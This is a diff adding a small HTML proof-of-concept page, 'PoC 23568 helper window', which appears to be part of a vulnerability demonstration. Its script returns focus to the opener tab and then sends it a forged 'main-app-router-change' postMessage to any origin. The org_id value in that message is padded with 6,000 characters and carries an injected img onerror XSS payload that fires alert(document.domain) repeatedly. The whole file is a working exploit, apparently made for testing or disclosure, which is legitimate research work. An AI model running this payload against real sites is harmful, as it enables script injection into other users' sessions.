@@ -1,0 +1,24 @@
+<!doctype html>
+<html>
+<head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>PoC 23568 helper window</title>
+<style>body{background:#111;color:#0f0;font-family:monospace;font-size:13px;padding:10px}</style></head>
+<body>
+<h3>PoC 23568 helper window</h3>
+<div id="log"></div>
+<script>
+function log(s){document.getElementById('log').innerHTML += '<div>['+new Date().toISOString()+'] '+s+'</div>';}
+var t = window.opener;
+log('helper ready, opener = ' + (t ? 'present' : 'missing'));
+// give the display straight back to the opener tab so the attacker page stays visible
+setTimeout(function(){ try { t.focus(); } catch(e){} }, 300);
+setTimeout(function(){
+  var pad = new Array(6001).join('A');
+  var payload = pad + '"><img src=x onerror="setInterval(function(){alert(document.domain)},1200)">';
+  t.postMessage({type:'main-app-router-change', params:{pathname:'/manage/info', query:{org_id: payload}}}, '*');
+  log('posted main-app-router-change to opener');
+  t.focus();
+}, 11000);
+</script>
+</body>
+</html>
